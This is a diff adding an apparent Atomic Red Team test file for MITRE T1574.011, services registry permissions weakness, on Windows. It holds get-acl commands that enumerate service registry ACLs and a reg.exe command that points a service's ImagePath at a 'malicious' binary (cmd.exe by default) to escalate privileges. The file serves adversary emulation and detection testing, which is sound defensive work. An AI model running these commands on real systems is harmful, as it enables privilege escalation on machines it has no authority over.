@@ -1,0 +1,45 @@
+technique_id: T1574.011
+name: 'Hijack Execution Flow: Services Registry Permissions Weakness'
+platform: windows
+tests:
+- name: Service Registry Permissions Weakness
+  description: 'Service registry permissions weakness check and then which can lead
+    to privilege escalation with ImagePath. eg.
+
+    reg add "HKLM\SYSTEM\CurrentControlSet\Services\#{weak_service_name}" /f /v ImagePath
+    /d "C:\temp\AtomicRedteam.exe"'
+  command: 'get-acl REGISTRY::HKLM\SYSTEM\CurrentControlSet\Services\* |FL
+
+    get-acl REGISTRY::HKLM\SYSTEM\CurrentControlSet\Services\#{weak_service_name}
+    |FL
+
+    '
+  cleanup: ''
+  input_arguments:
+    weak_service_name:
+      description: weak service check
+      type: string
+      default: weakservicename
+- name: Service ImagePath Change with reg.exe
+  description: Change Service registry ImagePath of a bengin service to a malicious
+    file
+  command: 'reg.exe add "HKLM\SYSTEM\CurrentControlSet\Services\#{weak_service_name}"
+    /f /v ImagePath /d "#{malicious_service_path}"
+
+    '
+  cleanup: 'sc.exe delete #{weak_service_name}
+
+    '
+  input_arguments:
+    weak_service_name:
+      description: weak service name
+      type: string
+      default: calcservice
+    weak_service_path:
+      description: weak service path
+      type: string
+      default: '%windir%\system32\win32calc.exe'
+    malicious_service_path:
+      description: malicious service path
+      type: string
+      default: '%windir%\system32\cmd.exe'
